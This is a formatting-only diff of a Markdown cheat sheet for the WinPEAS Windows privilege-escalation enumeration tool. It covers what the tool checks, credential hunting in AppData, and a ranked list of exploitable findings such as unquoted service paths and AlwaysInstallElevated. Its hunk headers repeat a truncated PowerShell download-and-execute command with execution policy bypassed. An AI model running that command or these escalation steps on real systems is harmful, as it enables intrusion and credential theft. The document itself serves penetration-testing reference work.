@@ -39,7 +39,7 @@ powershell -ep bypass -c "IEX (New-Object Net.WebClient).DownloadString('http://
 ## Key Enumeration Areas
 
 | Category | What's Checked | Critical Findings |
-|----------|---|---|
+| ----------|---|---|
 | **System Info** | Windows version, build, architecture, UAC | Unpatched OS, UAC disabled |
 | **Users & Groups** | Local admins, RDP users, group members | Overprivileged users, domain admins |
 | **Network** | Network adapters, firewall rules, listening ports | Cleartext protocols, open admin ports |
@@ -58,7 +58,7 @@ powershell -ep bypass -c "IEX (New-Object Net.WebClient).DownloadString('http://
 ## Core Flags
 
 | Flag | Description |
-|---|---|
+| ---|---|
 | `quiet` | Print findings only, minimal output |
 | `-OutputFormat <format>` | HTML / CSV / TEXT (PowerShell only) |
 | `-FilePath <path>` | Save to file |
@@ -68,12 +68,14 @@ powershell -ep bypass -c "IEX (New-Object Net.WebClient).DownloadString('http://
 ## Common Workflows
 
 ### Full enumeration
+
 ```cmd
 winpeas.exe > enum_full.txt
 # Review for: unquoted paths, weak service perms, DLL hijacking, creds in AppData
 ```
 
 ### Focused credential hunt
+
 ```cmd
 # After running WinPEAS, look for:
 # - Browser data in AppData
@@ -83,6 +85,7 @@ winpeas.exe > enum_full.txt
 ```
 
 ### Service vulnerability assessment
+
 ```cmd
 # WinPEAS output shows:
 # 1. Service binary path (check for quotes)
@@ -92,6 +95,7 @@ winpeas.exe > enum_full.txt
 ```
 
 ### Before/After Enumeration
+
 ```cmd
 # Run once at initial shell
 # Run again after low-priv escalation
@@ -101,6 +105,7 @@ winpeas.exe > enum_full.txt
 ## Key Findings Priority
 
 🔴 **CRITICAL** — Exploitable immediately:
+
 - Unquoted service paths + writable directory
 - Weak service permissions + SYSTEM service
 - `AlwaysInstallElevated = 1`
@@ -109,6 +114,7 @@ winpeas.exe > enum_full.txt
 - Unpatched kernel (CVE with public exploit)
 
 🟠 **HIGH** — Likely exploitable:
+
 - DLL hijacking opportunities
 - Scheduled task running as SYSTEM with weak script perms
 - Weak NTFS ACLs on system directories
@@ -124,6 +130,7 @@ winpeas.exe > enum_full.txt
 | Writable service binary | Replace binary or re-point service path if ACLs allow |
 
 🟡 **MEDIUM** — Context-dependent:
+
 - Cached credentials (requires specific auth method)
 - Browser stored data (requires unlock)
 - Unused admin credentials
@@ -131,6 +138,7 @@ winpeas.exe > enum_full.txt
 ## Output Interpretation
 
 WinPEAS marks high-risk findings with:
+
 - 🔴 Red highlight or `[!]` prefix
 - Yellow/orange for medium risk
 - Green for low risk
